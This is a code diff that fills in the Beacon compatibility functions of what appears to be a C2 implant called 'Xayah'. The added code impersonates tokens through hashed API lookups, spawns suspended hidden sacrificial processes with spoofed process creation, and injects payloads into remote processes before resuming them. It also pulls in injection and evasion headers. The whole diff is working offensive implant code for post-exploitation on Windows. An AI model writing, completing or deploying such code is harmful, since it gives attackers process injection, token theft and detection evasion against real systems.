@@ -10,6 +10,8 @@
 #include <Memory.h>
 #include <Debug.h>
 #include <Crypt.h>
+#include <Inject.h>
+#include <Evasion.h>
 
 
 /* Win64 */
@@ -995,17 +997,58 @@ XAYAH VOID BeaconFormatInt(
     format->buffer += 4;
 }
 
+typedef BOOL (WINAPI *FN_ImpersonateLoggedOnUser)( HANDLE );
+typedef BOOL (WINAPI *FN_RevertToSelf)( VOID );
+typedef DWORD (WINAPI *FN_GetProcessId)( HANDLE );
+
+static XAYAH VOID BeaconCopySpawnPath( BOOL x86, PCHAR Buf, INT Len )
+{
+    PCHAR path;
+
+    (void)x86;
+    if ( ! Buf || Len <= 0 )
+        return;
+    path = XStrDup( XS_SPAWN_DEFAULT );
+    if ( ! path )
+        return;
+    {
+        SIZE_T n = StringLengthA( path );
+        if ( (INT)n >= Len )
+            n = (SIZE_T)Len - 1;
+        MemCopy( Buf, path, n );
+        Buf[ n ] = '\0';
+        RtlSecureZeroMemory( path, (UINT32)StringLengthA( path ) );
+        NtHeapFree( path );
+    }
+}
+
 XAYAH BOOL BeaconUseToken(
     IN HANDLE token
 ) {
-    // TODO: handle this
-    return TRUE;
+    NAMESPACE_XAYAH
+    FN_ImpersonateLoggedOnUser impersonate;
+
+    if ( ! token || ! Instance->Modules.Advapi32 )
+        return FALSE;
+    impersonate = (FN_ImpersonateLoggedOnUser)LdrFunction(
+        Instance->Modules.Advapi32, HASH_IMPERSONATELOGGEDONUSER );
+    if ( ! impersonate )
+        return FALSE;
+    return impersonate( token );
 }
 
 XAYAH VOID BeaconRevertToken(
     IN VOID
 ) {
-    // TODO: handle this
+    NAMESPACE_XAYAH
+    FN_RevertToSelf revert;
+
+    if ( ! Instance->Modules.Advapi32 )
+        return;
+    revert = (FN_RevertToSelf)LdrFunction(
+        Instance->Modules.Advapi32, HASH_REVERTTOSELF );
+    if ( revert )
+        revert();
 }
 
 XAYAH VOID BeaconGetSpawnTo(
@@ -1013,7 +1056,7 @@ XAYAH VOID BeaconGetSpawnTo(
     OUT char* buffer,
     IN  int   length
 ) {
-    // TODO: handle this
+    BeaconCopySpawnPath( x86, buffer, length );
 }
 
 XAYAH BOOL BeaconSpawnTemporaryProcess(
@@ -1022,7 +1065,28 @@ XAYAH BOOL BeaconSpawnTemporaryProcess(
     OUT STARTUPINFO*         sInfo,
     OUT PROCESS_INFORMATION* pInfo
 ) {
-    return FALSE;
+    NAMESPACE_XAYAH
+    CHAR path[ MAX_PATH ];
+    BOOL ok = FALSE;
+
+    (void)ignoreToken;
+    if ( ! sInfo || ! pInfo )
+        return FALSE;
+
+    MemSet( path, 0, sizeof( path ) );
+    BeaconCopySpawnPath( x86, path, (INT)sizeof( path ) );
+    if ( path[ 0 ] == '\0' )
+        return FALSE;
+
+    MemSet( sInfo, 0, sizeof( STARTUPINFOA ) );
+    sInfo->cb = sizeof( STARTUPINFOA );
+    MemSet( pInfo, 0, sizeof( PROCESS_INFORMATION ) );
+
+    ok = SpoofCreateProcessA(
+        path, NULL, NULL, NULL, FALSE,
+        CREATE_SUSPENDED | CREATE_NO_WINDOW,
+        NULL, NULL, sInfo, pInfo );
+    return ok;
 }
 
 XAYAH VOID BeaconInjectProcess(
@@ -1034,7 +1098,29 @@ XAYAH VOID BeaconInjectProcess(
     IN char*  arg,
     IN int    a_len
 ) {
-    // TODO: handle this
+    NAMESPACE_XAYAH
+    DWORD                 targetPid = (DWORD)pid;
+    FN_GetProcessId       getPid;
+    DWORD                 status;
+
+    if ( ! payload || p_len <= 0 || p_offset < 0 || p_offset >= p_len )
+        return;
+
+    if ( targetPid == 0 && hProc && Instance->Modules.Kernel32 ) {
+        getPid = (FN_GetProcessId)LdrFunction(
+            Instance->Modules.Kernel32, HASH_GETPROCESSID );
+        if ( getPid )
+            targetPid = getPid( hProc );
+    }
+    if ( targetPid == 0 )
+        return;
+
+    status = InjectRemote(
+        targetPid, TRUE,
+        payload, (SIZE_T)p_len, (UINT64)p_offset,
+        arg, (SIZE_T)a_len, 0 );
+    if ( status != 0 )
+        TransmitPrintf( XAYAH_CB_ERROR, "BeaconInjectProcess failed", 26 );
 }
 
 XAYAH VOID BeaconInjectTemporaryProcess(
@@ -1045,13 +1131,38 @@ XAYAH VOID BeaconInjectTemporaryProcess(
     IN  char*                arg,
     IN  int                  a_len
 ) {
-    // TODO: handle this
+    NAMESPACE_XAYAH
+    DWORD status;
+
+    if ( ! pInfo || ! payload || p_len <= 0 || p_offset < 0 || p_offset >= p_len )
+        return;
+
+    status = InjectRemote(
+        pInfo->dwProcessId, TRUE,
+        payload, (SIZE_T)p_len, (UINT64)p_offset,
+        arg, (SIZE_T)a_len, 0 );
+    if ( status != 0 ) {
+        TransmitPrintf( XAYAH_CB_ERROR, "BeaconInjectTemporaryProcess failed", 35 );
+        Instance->Win32.TerminateProcess( pInfo->hProcess, 1 );
+        return;
+    }
+    if ( Instance->Win32.ResumeThread )
+        Instance->Win32.ResumeThread( pInfo->hThread );
 }
 
 XAYAH VOID BeaconCleanupProcess(
     IN PROCESS_INFORMATION* pInfo
 ) {
-    // TODO: handle this
+    NAMESPACE_XAYAH
+
+    if ( ! pInfo )
+        return;
+    if ( pInfo->hThread )
+        Instance->Win32.CloseHandle( pInfo->hThread );
+    if ( pInfo->hProcess )
+        Instance->Win32.CloseHandle( pInfo->hProcess );
+    pInfo->hThread  = NULL;
+    pInfo->hProcess = NULL;
 }
 
 XAYAH BOOL toWideChar(
@@ -1059,6 +1170,14 @@ XAYAH BOOL toWideChar(
     OUT wchar_t* dst,
     IN  int      max
 ) {
-    // TODO: handle this
-    return FALSE;
+    INT i = 0;
+
+    if ( ! src || ! dst || max <= 0 )
+        return FALSE;
+    while ( src[ i ] && i < max - 1 ) {
+        dst[ i ] = (WCHAR)(UCHAR)src[ i ];
+        i++;
+    }
+    dst[ i ] = L'\0';
+    return TRUE;
 }
